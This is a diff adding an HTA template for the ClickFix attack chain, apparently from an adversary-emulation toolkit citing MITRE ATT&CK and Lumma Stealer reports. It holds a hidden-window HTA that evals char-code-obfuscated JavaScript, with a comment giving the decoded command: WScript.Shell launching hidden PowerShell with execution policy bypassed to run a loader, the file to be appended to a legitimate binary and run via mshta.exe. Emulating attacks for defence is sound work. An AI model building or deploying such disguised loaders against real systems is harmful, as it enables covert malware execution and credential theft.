@@ -1,0 +1,23 @@
+// HTA template that will be filled in with obfuscated JavaScript to execute the PowerShell loader scripts
+// as part of the ClickFix attack chain. The HTA content will be appended to a legitimate binary and
+// executed via mshta.exe.
+//
+// MITRE ATT&CK techniques: 
+//  - T1218.005: System Binary Proxy Execution: Mshta
+//  - T1059.007: Command and Scripting Interpreter: JavaScript
+//  - T1027: Obfuscated Files or Information
+// CTI references:
+//  - https://blog.qualys.com/vulnerabilities-threat-research/2024/10/20/unmasking-lumma-stealer-analyzing-deceptive-tactics-with-fake-captcha
+//  - https://unit42.paloaltonetworks.com/preventing-clickfix-attack-vector/
+//  - https://www.microsoft.com/en-us/security/blog/2025/05/21/lumma-stealer-breaking-down-the-delivery-techniques-and-capabilities-of-a-prolific-infostealer/
+//  - netskope.com/blog/beyond-signatures-detecting-lumma-stealer-with-an-ml-powered-sandbox
+
+<HTA:APPLICATION CAPTION = "no" BORDER = "none" SHOWTASKBAR = "no" WINDOWSTATE = "minimize" SYSMENU = "no" SCROLL = "no">
+</HTA:APPLICATION>
+<script>
+{DECODE_TABLE_PLACEHOLDER}
+// Will decode to: var runner = new ActiveXObject("WScript.Shell"); runner.run("powershell.exe -w 1 -ep Unrestricted -nop 'POWERSHELL BLOB'", 0, true);
+var main_routine = String.fromCharCode({OBFUSCATED_JS_PLACEHOLDER});
+eval(main_routine);
+window.close();
+</script>
